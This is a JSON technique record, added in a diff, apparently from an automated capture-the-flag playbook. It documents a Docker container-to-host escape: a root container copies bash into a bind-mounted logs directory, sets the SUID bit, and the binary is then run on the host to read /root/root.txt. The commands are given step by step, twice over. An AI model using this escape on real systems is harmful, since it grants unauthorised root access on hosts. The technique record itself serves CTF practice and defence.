@@ -1,0 +1,295 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "docker-bind-mount-suid-host-escape",
+  "technique_id": "TECH-4573A6D863B7806C",
+  "name": "Docker bind-mount SUID host escape",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "containers",
+  "platform": "Docker containers with host bind mounts",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Docker",
+    "Linux",
+    "SUID",
+    "bind mounts"
+  ],
+  "description": "A container running as root with a writable host bind mount can create a root-owned SUID binary inside the mount. Because the mount is the host filesystem, executing that binary on the host yields euid 0. This is a common container-to-host escape when a logs or uploads directory is bind-mounted.",
+  "concept": "Escape a root container to the host by planting a SUID binary in a shared volume.",
+  "objective": "Escape a root container to the host by planting a SUID binary in a shared volume.",
+  "prerequisites": [],
+  "indicators": [
+    "docker-compose volumes: ./logs:/logs",
+    "container process runs as root",
+    "host directory writable by the low-privileged user",
+    "RCE inside container"
+  ],
+  "flag_method": {
+    "method": "Use a root container's host bind mount to plant a SUID binary, then execute it on the host.",
+    "location": "/root on the host",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Bind mounts cross the container boundary; a root container can write host-owned files.",
+    "SUID bits survive the bind mount and are honored on the host.",
+    "A writable logs/uploads mount plus container RCE is a direct host root path."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Umbrella: the Node eval RCE created /logs/bash as root with mode 4777, and /home/claire-r/timeTracker-src/logs/bash -p on the host read /root/root.txt.",
+    "evidence": "SUID root bash in the bind-mounted logs directory and euid=0 on the host. No live flag is stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T19:31:37.939515+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Umbrella: the Node eval RCE created /logs/bash as root with mode 4777, and /home/claire-r/timeTracker-src/logs/bash -p on the host read /root/root.txt. SUID root bash in the bind-mounted logs directory and euid=0 on the host. No live flag is stored here.",
+  "when": {
+    "signals": [
+      "container RCE as root",
+      "host bind mount identified",
+      "host user can execute files in the mount"
+    ],
+    "services": [
+      "http",
+      "ssh"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "mount",
+      "order": 1,
+      "phase": "recon",
+      "title": "Identify the bind mount and container user",
+      "action": "Read docker-compose.yml, the Dockerfile, or /proc/mounts. Confirm a host path is mounted into the container and the container process is root.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat docker-compose.yml; id; mount | grep -E 'logs|uploads'",
+      "commands": [
+        {
+          "shell": "cat docker-compose.yml; id; mount | grep -E 'logs|uploads'",
+          "description": "",
+          "expected": "A volume such as ./logs:/logs and uid=0 inside the container."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A volume such as ./logs:/logs and uid=0 inside the container.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect /proc/self/mountinfo and the running process owner.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "plant",
+      "order": 2,
+      "phase": "exploit",
+      "title": "Create a SUID bash in the shared mount",
+      "action": "From RCE inside the root container, copy bash into the mounted directory and set SUID/SGID. The file appears root-owned on the host.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cp /bin/bash /logs/bash && chmod 4777 /logs/bash",
+      "commands": [
+        {
+          "shell": "cp /bin/bash /logs/bash && chmod 4777 /logs/bash",
+          "description": "",
+          "expected": "The host sees -rwsrwxrwx root root logs/bash."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The host sees -rwsrwxrwx root root logs/bash.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a small C setuid(0) binary if bash is restricted.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "host",
+      "order": 3,
+      "phase": "post",
+      "title": "Run the SUID binary on the host",
+      "action": "Execute the planted binary from the host with -p to preserve the effective UID.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "/home/USER/app/logs/bash -p -c 'id; cat /root/root.txt'",
+      "commands": [
+        {
+          "shell": "/home/USER/app/logs/bash -p -c 'id; cat /root/root.txt'",
+          "description": "",
+          "expected": "euid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "euid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If noexec is set on the mount, copy the binary to /tmp first.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "mount",
+      "order": 1,
+      "phase": "recon",
+      "title": "Identify the bind mount and container user",
+      "action": "Read docker-compose.yml, the Dockerfile, or /proc/mounts. Confirm a host path is mounted into the container and the container process is root.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat docker-compose.yml; id; mount | grep -E 'logs|uploads'",
+      "commands": [
+        {
+          "shell": "cat docker-compose.yml; id; mount | grep -E 'logs|uploads'",
+          "description": "",
+          "expected": "A volume such as ./logs:/logs and uid=0 inside the container."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A volume such as ./logs:/logs and uid=0 inside the container.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect /proc/self/mountinfo and the running process owner.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "plant",
+      "order": 2,
+      "phase": "exploit",
+      "title": "Create a SUID bash in the shared mount",
+      "action": "From RCE inside the root container, copy bash into the mounted directory and set SUID/SGID. The file appears root-owned on the host.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cp /bin/bash /logs/bash && chmod 4777 /logs/bash",
+      "commands": [
+        {
+          "shell": "cp /bin/bash /logs/bash && chmod 4777 /logs/bash",
+          "description": "",
+          "expected": "The host sees -rwsrwxrwx root root logs/bash."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The host sees -rwsrwxrwx root root logs/bash.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a small C setuid(0) binary if bash is restricted.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "host",
+      "order": 3,
+      "phase": "post",
+      "title": "Run the SUID binary on the host",
+      "action": "Execute the planted binary from the host with -p to preserve the effective UID.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "/home/USER/app/logs/bash -p -c 'id; cat /root/root.txt'",
+      "commands": [
+        {
+          "shell": "/home/USER/app/logs/bash -p -c 'id; cat /root/root.txt'",
+          "description": "",
+          "expected": "euid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "euid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If noexec is set on the mount, copy the binary to /tmp first.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "docker-compose",
+    "curl",
+    "bash"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T19:31:37.939751+00:00",
+  "updated_at": "2026-12-02T19:31:37.963521+00:00"
+}
